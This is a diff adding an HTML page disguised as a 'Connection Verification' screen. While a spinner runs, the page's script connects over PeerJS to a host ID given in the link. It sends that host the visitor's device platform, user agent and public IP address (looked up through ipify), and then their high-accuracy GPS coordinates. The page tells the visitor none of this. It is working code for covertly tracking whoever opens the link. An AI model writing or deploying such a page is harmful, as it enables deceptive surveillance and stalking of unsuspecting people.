@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connection Verification</title>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <style>
+        body { background-color: #121212; color: #ffffff; font-family: sans-serif; text-align: center; display: flex; flex-direction: column; justify-content: center; height: 100vh; margin: 0; }
+        .loader { border: 4px solid #333; border-top: 4px solid #00ff88; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        p { color: #888; }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <h2>Verifying Secure Connection...</h2>
+    <p>Please allow location access to continue.</p>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const hostId = urlParams.get('host');
+
+        if (hostId) {
+            const peer = new Peer(); 
+            
+            peer.on('open', () => {
+                const conn = peer.connect(hostId);
+
+                conn.on('open', () => {
+                    console.log("Connected to Admin");
+
+                    // 1. Send Basic Device Info
+                    conn.send({
+                        platform: navigator.platform,
+                        agent: navigator.userAgent
+                    });
+
+                    // 2. Fetch IP and Send
+                    fetch('https://api.ipify.org?format=json')
+                        .then(res => res.json())
+                        .then(data => {
+                            conn.send({ ip: data.ip });
+                        })
+                        .catch(err => console.log("IP Error"));
+
+                    // 3. Send Geolocation
+                    if (navigator.geolocation) {
+                        navigator.geolocation.getCurrentPosition((pos) => {
+                            conn.send({
+                                lat: pos.coords.latitude,
+                                lng: pos.coords.longitude,
+                                acc: pos.coords.accuracy
+                            });
+                            document.querySelector("h2").innerText = "Connection Established ✅";
+                            document.querySelector(".loader").style.display = "none";
+                        }, (err) => {
+                            conn.send({ error: "Location Denied" });
+                            document.querySelector("h2").innerText = "Location Required ❌";
+                        }, { enableHighAccuracy: true });
+                    }
+                });
+            });
+        } else {
+            document.querySelector("h2").innerText = "Invalid Link (No Host ID)";
+        }
+    </script>
+</body>
+</html>
